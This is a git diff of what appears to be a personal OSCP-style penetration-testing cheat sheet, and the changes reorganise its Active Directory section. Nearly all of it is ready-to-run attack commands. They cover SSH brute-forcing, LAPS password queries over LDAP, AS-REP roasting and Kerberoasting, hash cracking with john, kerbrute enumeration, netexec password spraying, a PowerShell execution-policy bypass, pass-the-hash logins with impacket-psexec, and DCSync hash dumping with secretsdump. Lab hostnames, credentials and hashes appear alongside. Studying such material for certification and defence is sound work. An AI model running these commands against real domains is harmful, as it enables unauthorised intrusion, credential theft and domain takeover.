@@ -124,43 +124,49 @@ or  when you don't have user info
 `nmap -p 22 --script ssh-brute.nse <target> -vvv`
 
 
-## case: AD set
+## case: AD set, Active Directory 
 
 ### 389/tcp LDAP
 - `ldapsearch -H ldap://192.168.241.122  -x -s base namingcontexts `
 - `ldapsearch -H ldap://192.168.241.122 -x -b"DC=hutch,DC=offsec"`
 - `ldapsearch -x -H ldap://192.168.241.122 -D 'hutch\username' -w 'password' -b 'dc=hutch,dc=offsec' "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd`
 
-
-```
- GetNPUsers.py DC1.DC2/ -dc-ip $IP
-
- ### get user info from AD 
- impacket-GetUserSPNs -request -dc-ip <domain url or ip> <domain host name>   (as anonymouse user request)
+### Try to get user info from AD as anonymouse
+- GetNPUsers.py DC1.DC2/ -dc-ip $IP
+- impacket-GetUserSPNs -request -dc-ip <domain url or ip> <domain host name>   (as anonymouse user request)
  e.g. GetNPUsers.py htb.local/ -dc-ip forest.htb -request
 
+```
+ 
+### If we got a username/password, we can try:
+- [On kali] netexec (instead of crackmapaexec), impacket-GetNPUsers/GetNPUsers.py,  secrets-dump  to get more users' hash info. 
+- [On kali] upload file/ntlm_theft and responder 
+- [In a windows machine] mimikatz, Invoke-Kerberoast.ps1
+- [On kali] impacket-psexec: login to the host as admin
+
+### Try impacket-GetUserSPNs
  impacket-GetUserSPNs -request -dc-ip 172.16.214.10 MEDTECH.com/leon (PWD: rabbit:))    
  --> get administartor hash info
  john --wordlist=/usr/share/wordlists/rockyou.txt admin.txt  to crack hash
 
-### Try kerbrute   
+#### Try kerbrute   
 kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
-### Use username, password or hash info
+#### Use username, password or hash info
 netexec <target(s)> -u username -p password --continue-on-success
 netexec <target(s)> -u username -p password --local-auth
 netexec <target(s)> -u ~/file_containing_usernames -p ~/file_containing_passwords 
 
-## must run in a domain user. otherwise it will output error msg.
+#### must run in a domain user. otherwise it will output error msg.
 powershell -ep bypass
 PS C:\Users\Public> import-module ./Invoke-Kerberoast.ps1
 PS C:\Users\Public> Invoke-Kerberoast -erroraction silentlycontinue -OutputFormat Hashcat | Select-Object Hash | Out-File -filepath hash.txt -Width 8000
 
-### Use admin NTLM hashes to authenticate/login to the target.
+#### Use admin NTLM hashes to authenticate/login to the target.
 impacket-psexec <domain>/administrator:"<password>"@192.168.246.189
 impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4178747494 joe@172.16.206.11
 
-### After pwnd DC, dcsync to dump hash info
+#### After pwnd DC, dcsync to dump hash info
 # -just-dc: Extract only NTDS.DIT (NTLM hashes and kerberos keys).
 impacket-secretsdump -just-dc example.local/username:password@<dc-ip>
 # -just-dc-ntlm: Extract only NTDS.DIT data (NTLM hashes only).
@@ -168,6 +174,7 @@ impacket-secretsdump -just-dc-ntlm example.local/username:password@<dc-ip>
 ```
 
 ### Try using bloodhound  as the one of last methods
+https://github.com/WDavid404/OSCP/issues/5#issuecomment-2266691234
 one example: 
  https://daemonexala.medium.com/hack-the-box-forest-without-metasploit-tjnulls-list-for-oscp-3260e035a4bd
  
